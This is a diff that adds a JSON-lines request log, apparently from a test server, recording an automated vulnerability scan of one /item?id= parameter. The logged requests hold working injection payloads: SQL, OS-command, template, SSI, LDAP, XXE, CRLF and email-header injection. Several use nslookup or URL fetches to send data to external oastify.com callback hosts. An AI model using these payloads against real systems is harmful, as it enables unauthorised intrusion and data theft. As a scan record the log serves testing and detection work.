@@ -1,0 +1,354 @@
+{"t0": 1796969020.838, "t1": 1796969020.84, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969020.841, "t1": 1796969020.841, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969021.027, "t1": 1796969021.029, "m": "GET", "raw": "/item?id=(select extractvalue(xmltype('<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE root [ <!ENTITY % oiosg SYSTEM \"http://ajxhg1szbsh1a5o1ugkqyviybphi58tbh24ssh.oasti'||'fy.com/\">%oiosg;]>'),'/l') from dual) ", "slept": 0.0}
+{"t0": 1796969021.043, "t1": 1796969021.043, "m": "GET", "raw": "/item?id=1'||(select extractvalue(xmltype('<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE root [ <!ENTITY % oiosg SYSTEM \"http://kvjrsb49n2tbmf0b6qw0a5u8nztshi5mtdg34s.oasti'||'fy.com/\">%oiosg;]>'),'/l') from dual)||' ", "slept": 0.0}
+{"t0": 1796969021.053, "t1": 1796969021.054, "m": "GET", "raw": "/item?id=1;declare @q varchar(99);set @q='\\\\1mo8jsvqejksdwrsx7nh1mlpegk98zwqmed13ps.oasti'+'fy.com\\qol'; exec master.dbo.xp_dirtree @q;--  ", "slept": 0.0}
+{"t0": 1796969021.06, "t1": 1796969021.061, "m": "GET", "raw": "/item?id=1';declare @q varchar(99);set @q='\\\\c5ij23e1xu33w7a3gi6skx40xr3kraf16pxcn0c.oasti'+'fy.com\\ycp'; exec master.dbo.xp_dirtree @q;--  ", "slept": 0.0}
+{"t0": 1796969021.067, "t1": 1796969021.068, "m": "GET", "raw": "/item?id=1);declare @q varchar(99);set @q='\\\\twt0tk5iobukno1k7zx9bevho8u1ir6iy6ptfh4.oasti'+'fy.com\\ndd'; exec master.dbo.xp_dirtree @q;--  ", "slept": 0.0}
+{"t0": 1796969021.075, "t1": 1796969021.076, "m": "GET", "raw": "/item?id=1');declare @q varchar(99);set @q='\\\\xhi4eoqm9ffo8smos3idwigl9cf53vrmkabx1lq.oasti'+'fy.com\\zss'; exec master.dbo.xp_dirtree @q;--  ", "slept": 0.0}
+{"t0": 1796969021.087, "t1": 1796969021.087, "m": "GET", "raw": "/item?id=(select load_file('\\\\\\\\br6io200jtp2i6w22hsr6wqzjqpjd9103oubkz9.oastify.com\\\\lxe')) ", "slept": 0.0}
+{"t0": 1796969021.093, "t1": 1796969021.094, "m": "GET", "raw": "/item?id=1'+(select load_file('\\\\\\\\2il9ftrrakgt9xntt8jixnhqahga40srvfm2cq1.oastify.com\\\\htz'))+' ", "slept": 0.0}
+{"t0": 1796969021.1, "t1": 1796969021.1, "m": "GET", "raw": "/item?id=1 into outfile '\\\\\\\\5ntckwwufnlwe0swybol2qmtfkld93xu1is5it7.oastify.com\\\\iaj'; --  ", "slept": 0.0}
+{"t0": 1796969021.108, "t1": 1796969021.109, "m": "GET", "raw": "/item?id=1' ", "slept": 0.0}
+{"t0": 1796969021.482, "t1": 1796969041.482, "m": "GET", "raw": "/item?id=(select*from(select(sleep(20)))a) ", "slept": 20.0}
+{"t0": 1796969041.486, "t1": 1796969041.486, "m": "GET", "raw": "/item?id=(select*from(select(sleep(0)))a) ", "slept": 0.0}
+{"t0": 1796969041.488, "t1": 1796969061.489, "m": "GET", "raw": "/item?id=(select*from(select(sleep(20)))a) ", "slept": 20.0}
+{"t0": 1796969061.491, "t1": 1796969061.492, "m": "GET", "raw": "/item?id=(select*from(select(sleep(0)))a) ", "slept": 0.0}
+{"t0": 1796969061.494, "t1": 1796969081.494, "m": "GET", "raw": "/item?id=(select*from(select(sleep(20)))a) ", "slept": 20.0}
+{"t0": 1796969081.497, "t1": 1796969081.497, "m": "GET", "raw": "/item?id=(select*from(select(sleep(0)))a) ", "slept": 0.0}
+{"t0": 1796969081.499, "t1": 1796969101.5, "m": "GET", "raw": "/item?id=(select*from(select(sleep(20)))a) ", "slept": 20.0}
+{"t0": 1796969101.506, "t1": 1796969101.506, "m": "GET", "raw": "/item?id=113493628 or 4727=04727 ", "slept": 0.0}
+{"t0": 1796969101.508, "t1": 1796969101.509, "m": "GET", "raw": "/item?id=126545567 or 7176=7182 ", "slept": 0.0}
+{"t0": 1796969101.519, "t1": 1796969101.519, "m": "GET", "raw": "/item?id=190745932 or 9657=09657--  ", "slept": 0.0}
+{"t0": 1796969101.522, "t1": 1796969101.522, "m": "GET", "raw": "/item?id=177312012 or 5574=5581--  ", "slept": 0.0}
+{"t0": 1796969101.527, "t1": 1796969101.527, "m": "GET", "raw": "/item?id=1 and 9587=09587 ", "slept": 0.0}
+{"t0": 1796969101.529, "t1": 1796969101.529, "m": "GET", "raw": "/item?id=1 and 6325=6329 ", "slept": 0.0}
+{"t0": 1796969101.534, "t1": 1796969101.534, "m": "GET", "raw": "/item?id=1 and 9841=09841--  ", "slept": 0.0}
+{"t0": 1796969101.536, "t1": 1796969101.537, "m": "GET", "raw": "/item?id=1 and 8666=8674--  ", "slept": 0.0}
+{"t0": 1796969101.54, "t1": 1796969101.541, "m": "GET", "raw": "/item?id=115471838' or '4709'='4709 ", "slept": 0.0}
+{"t0": 1796969101.543, "t1": 1796969101.543, "m": "GET", "raw": "/item?id=140917038' or '6609'='6613 ", "slept": 0.0}
+{"t0": 1796969101.547, "t1": 1796969101.547, "m": "GET", "raw": "/item?id=121542895' or 5548=5548--  ", "slept": 0.0}
+{"t0": 1796969101.55, "t1": 1796969101.55, "m": "GET", "raw": "/item?id=122903458' or 6324=6331--  ", "slept": 0.0}
+{"t0": 1796969101.555, "t1": 1796969101.555, "m": "GET", "raw": "/item?id=1' and '9434'='9434 ", "slept": 0.0}
+{"t0": 1796969101.558, "t1": 1796969101.558, "m": "GET", "raw": "/item?id=1' and '4098'='4107 ", "slept": 0.0}
+{"t0": 1796969101.563, "t1": 1796969101.563, "m": "GET", "raw": "/item?id=1' and 4947=4947--  ", "slept": 0.0}
+{"t0": 1796969101.566, "t1": 1796969101.566, "m": "GET", "raw": "/item?id=1' and 8062=8063--  ", "slept": 0.0}
+{"t0": 1796969101.571, "t1": 1796969101.572, "m": "GET", "raw": "/item?id=1\" ", "slept": 0.0}
+{"t0": 1796969101.609, "t1": 1796969101.609, "m": "GET", "raw": "/item?id=y8k5qxygv2 ", "slept": 0.0}
+{"t0": 1796969101.614, "t1": 1796969101.615, "m": "GET", "raw": "/item?id=1jg6i4zko4a ", "slept": 0.0}
+{"t0": 1796969101.628, "t1": 1796969101.628, "m": "GET", "raw": "/item?id=1}}azutb'/\"<fshm4 ", "slept": 0.0}
+{"t0": 1796969101.63, "t1": 1796969101.631, "m": "GET", "raw": "/item?id=1%}ik33t'/\"<r186y ", "slept": 0.0}
+{"t0": 1796969101.634, "t1": 1796969101.634, "m": "GET", "raw": "/item?id=1ouqk2%>obj7k'/\"<m91aq ", "slept": 0.0}
+{"t0": 1796969101.639, "t1": 1796969121.639, "m": "GET", "raw": "/item?id=eval(compile('for x in range(1):\\n import time\\n time.sleep(20)','a','single')) ", "slept": 20.0}
+{"t0": 1796969121.642, "t1": 1796969121.642, "m": "GET", "raw": "/item?id=eval(compile('for x in range(1):\\n import time\\n time.sleep(0)','a','single')) ", "slept": 0.0}
+{"t0": 1796969121.644, "t1": 1796969141.644, "m": "GET", "raw": "/item?id=eval(compile('for x in range(1):\\n import time\\n time.sleep(20)','a','single')) ", "slept": 20.0}
+{"t0": 1796969141.647, "t1": 1796969141.648, "m": "GET", "raw": "/item?id=eval(compile('for x in range(1):\\n import time\\n time.sleep(0)','a','single')) ", "slept": 0.0}
+{"t0": 1796969141.651, "t1": 1796969161.651, "m": "GET", "raw": "/item?id=eval(compile('for x in range(1):\\n import time\\n time.sleep(20)','a','single')) ", "slept": 20.0}
+{"t0": 1796969161.653, "t1": 1796969161.654, "m": "GET", "raw": "/item?id=eval(compile('for x in range(1):\\n import time\\n time.sleep(0)','a','single')) ", "slept": 0.0}
+{"t0": 1796969161.656, "t1": 1796969181.656, "m": "GET", "raw": "/item?id=eval(compile('for x in range(1):\\n import time\\n time.sleep(20)','a','single')) ", "slept": 20.0}
+{"t0": 1796969181.669, "t1": 1796969181.669, "m": "GET", "raw": "/item?id=0mn7jrvpeikrdvrrx6ng1lloefk88ywqkh77vw.oastify.com ", "slept": 0.0}
+{"t0": 1796969181.672, "t1": 1796969181.673, "m": "GET", "raw": "/item?id=http://p2swzgbeu70gtk7gdv35ha1du40xoncd04nubj.oastify.com/?1 ", "slept": 0.0}
+{"t0": 1796969181.677, "t1": 1796969181.677, "m": "GET", "raw": "/item?id=1\r\nExpect: notright\r\nX: x ", "slept": 0.0}
+{"t0": 1796969181.679, "t1": 1796969181.679, "m": "GET", "raw": "/item?id=1\r\nEzpect: notright\r\nX: x ", "slept": 0.0}
+{"t0": 1796969181.682, "t1": 1796969181.682, "m": "GET", "raw": "/item?id=1\r\nTransfer-Encoding: x\r\nX: x ", "slept": 0.0}
+{"t0": 1796969181.684, "t1": 1796969181.685, "m": "GET", "raw": "/item?id=1\r\nTzansfer-Encoding: x\r\nX: x ", "slept": 0.0}
+{"t0": 1796969181.687, "t1": 1796969181.687, "m": "GET", "raw": "/item?id=1 HTTP/1.1\r\nExpect: notright\r\nX: x ", "slept": 0.0}
+{"t0": 1796969181.689, "t1": 1796969181.689, "m": "GET", "raw": "/item?id=1 HTTP/1.1\r\nEzpect: notright\r\nX: x ", "slept": 0.0}
+{"t0": 1796969181.691, "t1": 1796969181.691, "m": "GET", "raw": "/item?id=1 HTTP/1.1\r\nTransfer-Encoding: x\r\nX: x ", "slept": 0.0}
+{"t0": 1796969181.692, "t1": 1796969181.692, "m": "GET", "raw": "/item?id=1 HTTP/1.1\r\nTzansfer-Encoding: x\r\nX: x ", "slept": 0.0}
+{"t0": 1796969181.696, "t1": 1796969181.697, "m": "GET", "raw": "/item?id=nslookup -q=cname 9mwgj0vyerk0d4r0xfnp1ulxeokh87w0zoqbgz5.oastify.com.& ", "slept": 0.0}
+{"t0": 1796969181.699, "t1": 1796969181.699, "m": "GET", "raw": "/item?id=1|nslookup -q=cname uvt1sl4jnctlmp0l60waafuin9t2hs5otfg54u.oastify.com.& ", "slept": 0.0}
+{"t0": 1796969181.7, "t1": 1796969181.701, "m": "GET", "raw": "/item?id=1'\"`0&nslookup -q=cname d0ekx492svy4r854bj1tfyz1ssylmba8yzlp9e.oastify.com.&`' ", "slept": 0.0}
+{"t0": 1796969181.703, "t1": 1796969181.703, "m": "GET", "raw": "/item?id=1&nslookup -q=cname fudmr634mxs6laz65lvv90t3musngd48szfp3e.oastify.com.&'\\\"`0&nslookup -q=cname fudmr634mxs6laz65lvv90t3musngd48szfp3e.oastify.com.&`' ", "slept": 0.0}
+{"t0": 1796969181.705, "t1": 1796969181.705, "m": "GET", "raw": "/item?id=1|echo 10q9tmb0w2 g9jij88ug3||a #' |echo 10q9tmb0w2 g9jij88ug3||a #|\" |echo 10q9tmb0w2 g9jij88ug3||a # ", "slept": 0.0}
+{"t0": 1796969181.708, "t1": 1796969181.708, "m": "GET", "raw": "/item?id=1&echo yzognuveka ddzyp9fd4q& ", "slept": 0.0}
+{"t0": 1796969181.71, "t1": 1796969181.71, "m": "GET", "raw": "/item?id=1\"|echo osd9i8q1hg z5b3q628sx || ", "slept": 0.0}
+{"t0": 1796969181.713, "t1": 1796969181.713, "m": "GET", "raw": "/item?id=1'|echo ccgpx9mrcj azjbeshlud #xzwx ", "slept": 0.0}
+{"t0": 1796969181.718, "t1": 1796969181.718, "m": "GET", "raw": "/item?id=tg8nxy4btq)(objectClass=* ", "slept": 0.0}
+{"t0": 1796969181.72, "t1": 1796969181.72, "m": "GET", "raw": "/item?id=bgy5v6wraq)(!(objectClass=*) ", "slept": 0.0}
+{"t0": 1796969181.723, "t1": 1796969181.724, "m": "GET", "raw": "/item?id=*)(objectClass=* ", "slept": 0.0}
+{"t0": 1796969181.725, "t1": 1796969181.726, "m": "GET", "raw": "/item?id=*)(!(objectClass=*) ", "slept": 0.0}
+{"t0": 1796969181.777, "t1": 1796969181.778, "m": "GET", "raw": "/item?id=<yxd xmlns=\"http://a.b/\" xmlns:xsi=\"http://www.w3.org/2001/XMLSchema-instance\" xsi:schemaLocation=\"http://a.b/ http://rjeygisgb9hiamoiuxk7ycifb6hz5ptphg46sv.oastify.com/yxd.xsd\">yxd</yxd> ", "slept": 0.0}
+{"t0": 1796969181.782, "t1": 1796969181.782, "m": "GET", "raw": "/item?id=<iqs xmlns:xi=\"http://www.w3.org/2001/XInclude\"><xi:include href=\"http://312ayuastlzusy6uc92jgo0rtizbn1b2ztmja8.oastify.com/foo\"/></iqs> ", "slept": 0.0}
+{"t0": 1796969181.785, "t1": 1796969181.786, "m": "GET", "raw": "/item?id=1]]>>< ", "slept": 0.0}
+{"t0": 1796969181.79, "t1": 1796969181.79, "m": "GET", "raw": "/item?id=(function(){if(typeof eyrvs==='undefined'){var a=new Date();do{var b=new Date();}while(b-a<20000);eyrvs=1;}}()) ", "slept": 0.0}
+{"t0": 1796969181.793, "t1": 1796969181.794, "m": "GET", "raw": "/item?id=1'+(function(){if(typeof spcze===\"undefined\"){var a=new Date();do{var b=new Date();}while(b-a<20000);spcze=1;}}())+' ", "slept": 0.0}
+{"t0": 1796969181.798, "t1": 1796969181.799, "m": "GET", "raw": "/item?id=\"-->'-->`--><!--#set var=\"xj3\" value=\"wi23fnrlae\"--><!--#set var=\"zl5\" value=\"yk45hptncg\"--><!--#echo var=\"xj3\"--><!--#echo var=\"zl5\"--><!--#exec cmd=\"nslookup -q=cname j5pq2ae8x13aweaagp6zk447xy3rrhf9dx4ku8j.oastify.com\" --> ", "slept": 0.0}
+{"t0": 1796969181.804, "t1": 1796969181.805, "m": "GET", "raw": "/item?id=1\r\nBCC:upn1mlyjhcnlgpul00qa4foih9n2bszks8jv9jy@oastify.com\r\nlhf: f ", "slept": 0.0}
+{"t0": 1796969181.807, "t1": 1796969181.807, "m": "GET", "raw": "/item?id=1>\r\nBCC:yeg5bpnn6gcp5tjpp4fetjdm6dc60wooic9zzno@oastify.com\r\nhcj: n ", "slept": 0.0}
+{"t0": 1796969181.818, "t1": 1796969181.818, "m": "GET", "raw": "/item?id=rey0zj1fjn&xcoj29n2fg=1 ", "slept": 0.0}
+{"t0": 1796969181.825, "t1": 1796969181.826, "m": "GET", "raw": "/item?17sa8lushe=1 id=4r6lgcmek6&_method=POST", "slept": 0.0}
+{"t0": 1796969181.842, "t1": 1796969181.843, "m": "GET", "raw": "/item?id=1&(select extractvalue(xmltype('<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE root [ <!ENTITY % xcbot SYSTEM \"http://gcwn97l54ya73bh7nmdwr1b44vaoyemhabx1lq.oasti'||'fy.com/\">%xcbot;]>'),'/l') from dual)=1 ", "slept": 0.0}
+{"t0": 1796969181.847, "t1": 1796969181.847, "m": "GET", "raw": "/item?id=1&1'||(select extractvalue(xmltype('<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE root [ <!ENTITY % xcbot SYSTEM \"http://rwryti5go9uinm1i7xx7bcvfo6uzip6tunhd52.oasti'||'fy.com/\">%xcbot;]>'),'/l') from dual)||'=1 ", "slept": 0.0}
+{"t0": 1796969181.851, "t1": 1796969181.852, "m": "GET", "raw": "/item?id=1&1;declare @q varchar(99);set @q='\\\\yz15wp8nrgxpqt4pa40eejymrdx6lw9nzbtyjm8.oasti'+'fy.com\\luo'; exec master.dbo.xp_dirtree @q;-- =1 ", "slept": 0.0}
+{"t0": 1796969181.855, "t1": 1796969181.856, "m": "GET", "raw": "/item?id=1&1';declare @q varchar(99);set @q='\\\\ybd58pkn3g9p2tgpm4ceqjam3d96xwlncb6ywml.oasti'+'fy.com\\glv'; exec master.dbo.xp_dirtree @q;-- =1 ", "slept": 0.0}
+{"t0": 1796969181.858, "t1": 1796969181.859, "m": "GET", "raw": "/item?id=1&1);declare @q varchar(99);set @q='\\\\em4lj5v3ewk5d9r5xknu1zl2etkm8cw3orie82x.oasti'+'fy.com\\ztw'; exec master.dbo.xp_dirtree @q;-- =1 ", "slept": 0.0}
+{"t0": 1796969181.863, "t1": 1796969181.863, "m": "GET", "raw": "/item?id=1&1');declare @q varchar(99);set @q='\\\\3aea7ujs2l8u1yful9bjpo9r2i8bw1ksdg73xrm.oasti'+'fy.com\\cdw'; exec master.dbo.xp_dirtree @q;-- =1 ", "slept": 0.0}
+{"t0": 1796969181.869, "t1": 1796969181.869, "m": "GET", "raw": "/item?id=1&(select load_file('\\\\\\\\otlvqf2dl6rfkjyf4uu489scl3rwfm3d51zopce.oastify.com\\\\lhm'))=1 ", "slept": 0.0}
+{"t0": 1796969181.873, "t1": 1796969181.873, "m": "GET", "raw": "/item?id=1&1'+(select load_file('\\\\\\\\6w3dtx5voouxn11x7cxmbrvuoluei46v9j36tui.oastify.com\\\\kdr'))+'=1 ", "slept": 0.0}
+{"t0": 1796969181.877, "t1": 1796969181.878, "m": "GET", "raw": "/item?id=1&1 into outfile '\\\\\\\\5agc7wju2n8w10fwlbblpq9t2k8dw3kuoii58tx.oastify.com\\\\omw'; -- =1 ", "slept": 0.0}
+{"t0": 1796969181.882, "t1": 1796969181.883, "m": "GET", "raw": "/item?id=1&1'=1 ", "slept": 0.0}
+{"t0": 1796969181.888, "t1": 1796969201.889, "m": "GET", "raw": "/item?id=1&(select*from(select(sleep(20)))a)=1 ", "slept": 20.0}
+{"t0": 1796969201.891, "t1": 1796969201.891, "m": "GET", "raw": "/item?id=1&(select*from(select(sleep(0)))a)=1 ", "slept": 0.0}
+{"t0": 1796969201.893, "t1": 1796969221.894, "m": "GET", "raw": "/item?id=1&(select*from(select(sleep(20)))a)=1 ", "slept": 20.0}
+{"t0": 1796969221.897, "t1": 1796969221.898, "m": "GET", "raw": "/item?id=1&(select*from(select(sleep(0)))a)=1 ", "slept": 0.0}
+{"t0": 1796969221.9, "t1": 1796969241.901, "m": "GET", "raw": "/item?id=1&(select*from(select(sleep(20)))a)=1 ", "slept": 20.0}
+{"t0": 1796969241.904, "t1": 1796969241.905, "m": "GET", "raw": "/item?id=1&(select*from(select(sleep(0)))a)=1 ", "slept": 0.0}
+{"t0": 1796969241.908, "t1": 1796969261.908, "m": "GET", "raw": "/item?id=1&(select*from(select(sleep(20)))a)=1 ", "slept": 20.0}
+{"t0": 1796969261.91, "t1": 1796969261.911, "m": "GET", "raw": "/item?id=1&112884973 or 7517=07517=1 ", "slept": 0.0}
+{"t0": 1796969261.913, "t1": 1796969261.913, "m": "GET", "raw": "/item?id=1&178013829 or 3713=3716=1 ", "slept": 0.0}
+{"t0": 1796969261.915, "t1": 1796969261.916, "m": "GET", "raw": "/item?id=1&120385572 or 2389=02389-- =1 ", "slept": 0.0}
+{"t0": 1796969261.918, "t1": 1796969261.918, "m": "GET", "raw": "/item?id=1&158530097 or 8186=8188-- =1 ", "slept": 0.0}
+{"t0": 1796969261.92, "t1": 1796969261.92, "m": "GET", "raw": "/item?id=1&1 and 1691=01691=1 ", "slept": 0.0}
+{"t0": 1796969261.922, "t1": 1796969261.922, "m": "GET", "raw": "/item?id=1&1 and 9715=9720=1 ", "slept": 0.0}
+{"t0": 1796969261.925, "t1": 1796969261.925, "m": "GET", "raw": "/item?id=1&1 and 6608=06608-- =1 ", "slept": 0.0}
+{"t0": 1796969261.927, "t1": 1796969261.927, "m": "GET", "raw": "/item?id=1&1 and 2048=2051-- =1 ", "slept": 0.0}
+{"t0": 1796969261.93, "t1": 1796969261.93, "m": "GET", "raw": "/item?id=1&189063338' or '7069'='7069=1 ", "slept": 0.0}
+{"t0": 1796969261.932, "t1": 1796969261.932, "m": "GET", "raw": "/item?id=1&135592183' or '5240'='5245=1 ", "slept": 0.0}
+{"t0": 1796969261.935, "t1": 1796969261.935, "m": "GET", "raw": "/item?id=1&194924385' or 6640=6640-- =1 ", "slept": 0.0}
+{"t0": 1796969261.937, "t1": 1796969261.937, "m": "GET", "raw": "/item?id=1&135212773' or 5452=5459-- =1 ", "slept": 0.0}
+{"t0": 1796969261.94, "t1": 1796969261.94, "m": "GET", "raw": "/item?id=1&1' and '3109'='3109=1 ", "slept": 0.0}
+{"t0": 1796969261.942, "t1": 1796969261.942, "m": "GET", "raw": "/item?id=1&1' and '6043'='6051=1 ", "slept": 0.0}
+{"t0": 1796969261.945, "t1": 1796969261.945, "m": "GET", "raw": "/item?id=1&1' and 4051=4051-- =1 ", "slept": 0.0}
+{"t0": 1796969261.947, "t1": 1796969261.947, "m": "GET", "raw": "/item?id=1&1' and 9748=9754-- =1 ", "slept": 0.0}
+{"t0": 1796969261.95, "t1": 1796969261.95, "m": "GET", "raw": "/item?id=1&1\"=1 ", "slept": 0.0}
+{"t0": 1796969261.957, "t1": 1796969261.957, "m": "GET", "raw": "/item?id=1&nhybu2f18q=1 ", "slept": 0.0}
+{"t0": 1796969261.96, "t1": 1796969261.961, "m": "GET", "raw": "/item?id=1&1}}phahb'/\"<ak5b0=1 ", "slept": 0.0}
+{"t0": 1796969261.963, "t1": 1796969261.963, "m": "GET", "raw": "/item?id=1&1%}hvp80'/\"<lcenm=1 ", "slept": 0.0}
+{"t0": 1796969261.964, "t1": 1796969261.965, "m": "GET", "raw": "/item?id=1&1xox04%>bhlp0'/\"<k6u1t=1 ", "slept": 0.0}
+{"t0": 1796969261.967, "t1": 1796969281.967, "m": "GET", "raw": "/item?id=1&eval(compile('for x in range(1):\\n import time\\n time.sleep(20)','a','single'))=1 ", "slept": 20.0}
+{"t0": 1796969281.97, "t1": 1796969281.971, "m": "GET", "raw": "/item?id=1&eval(compile('for x in range(1):\\n import time\\n time.sleep(0)','a','single'))=1 ", "slept": 0.0}
+{"t0": 1796969281.973, "t1": 1796969301.974, "m": "GET", "raw": "/item?id=1&eval(compile('for x in range(1):\\n import time\\n time.sleep(20)','a','single'))=1 ", "slept": 20.0}
+{"t0": 1796969301.976, "t1": 1796969301.976, "m": "GET", "raw": "/item?id=1&eval(compile('for x in range(1):\\n import time\\n time.sleep(0)','a','single'))=1 ", "slept": 0.0}
+{"t0": 1796969301.978, "t1": 1796969321.978, "m": "GET", "raw": "/item?id=1&eval(compile('for x in range(1):\\n import time\\n time.sleep(20)','a','single'))=1 ", "slept": 20.0}
+{"t0": 1796969321.981, "t1": 1796969321.981, "m": "GET", "raw": "/item?id=1&eval(compile('for x in range(1):\\n import time\\n time.sleep(0)','a','single'))=1 ", "slept": 0.0}
+{"t0": 1796969321.983, "t1": 1796969341.983, "m": "GET", "raw": "/item?id=1&eval(compile('for x in range(1):\\n import time\\n time.sleep(20)','a','single'))=1 ", "slept": 20.0}
+{"t0": 1796969341.999, "t1": 1796969342.0, "m": "GET", "raw": "/item?id=1&(function(){if(typeof dbtjn==='undefined'){var a=new Date();do{var b=new Date();}while(b-a<20000);dbtjn=1;}}())=1 ", "slept": 0.0}
+{"t0": 1796969342.004, "t1": 1796969342.004, "m": "GET", "raw": "/item?id=1&1'+(function(){if(typeof pgodu===\"undefined\"){var a=new Date();do{var b=new Date();}while(b-a<20000);pgodu=1;}}())+'=1 ", "slept": 0.0}
+{"t0": 1796969342.009, "t1": 1796969342.01, "m": "GET", "raw": "/item?id=1&\"-->'-->`--><!--#set var=\"i38\" value=\"h27oz8b6uz\"--><!--#set var=\"k5a\" value=\"j49q1ad8w1\"--><!--#echo var=\"i38\"--><!--#echo var=\"k5a\"--><!--#exec cmd=\"nslookup -q=cname 4pubmvythmnvgzuv0aqk4poshjncb2zuxir5ht6.oastify.com\" -->=1 ", "slept": 0.0}
+{"t0": 1796969342.014, "t1": 1796969342.015, "m": "GET", "raw": "/item?id=1&1\r\nBCC:moetldxbg4mdfhtdzsp237nag1muakycr0lnbb0@oastify.com\r\nwet: k=1 ", "slept": 0.0}
+{"t0": 1796969342.019, "t1": 1796969342.019, "m": "GET", "raw": "/item?id=1&1>\r\nBCC:n8wu5ehc056ezidejt93n87b026vulidc16owcl@oastify.com\r\nfpw: t=1 ", "slept": 0.0}
+{"t0": 1796969342.025, "t1": 1796969342.025, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.029, "t1": 1796969342.029, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.032, "t1": 1796969342.033, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.036, "t1": 1796969342.036, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.04, "t1": 1796969342.04, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.043, "t1": 1796969342.043, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.047, "t1": 1796969342.048, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.052, "t1": 1796969342.052, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.054, "t1": 1796969342.055, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.058, "t1": 1796969342.059, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.062, "t1": 1796969342.063, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.067, "t1": 1796969342.067, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.071, "t1": 1796969342.072, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.076, "t1": 1796969342.076, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.08, "t1": 1796969342.08, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.084, "t1": 1796969342.084, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.088, "t1": 1796969342.088, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.093, "t1": 1796969342.093, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.099, "t1": 1796969342.099, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.105, "t1": 1796969342.105, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.109, "t1": 1796969342.11, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.114, "t1": 1796969342.114, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.12, "t1": 1796969342.121, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.125, "t1": 1796969342.125, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.131, "t1": 1796969342.132, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.137, "t1": 1796969342.137, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.14, "t1": 1796969342.141, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.146, "t1": 1796969342.146, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.149, "t1": 1796969342.15, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.153, "t1": 1796969342.153, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.156, "t1": 1796969342.157, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.16, "t1": 1796969342.161, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.164, "t1": 1796969342.165, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.168, "t1": 1796969342.168, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.172, "t1": 1796969342.173, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.177, "t1": 1796969342.177, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.181, "t1": 1796969342.181, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.184, "t1": 1796969342.185, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.189, "t1": 1796969342.19, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.194, "t1": 1796969342.195, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.2, "t1": 1796969342.201, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.206, "t1": 1796969342.206, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.21, "t1": 1796969342.211, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.217, "t1": 1796969342.217, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.223, "t1": 1796969342.223, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.229, "t1": 1796969342.229, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.236, "t1": 1796969342.237, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.241, "t1": 1796969342.242, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.245, "t1": 1796969342.246, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
+{"t0": 1796969342.251, "t1": 1796969342.252, "m": "GET", "raw": "/item?id=1 ", "slept": 0.0}
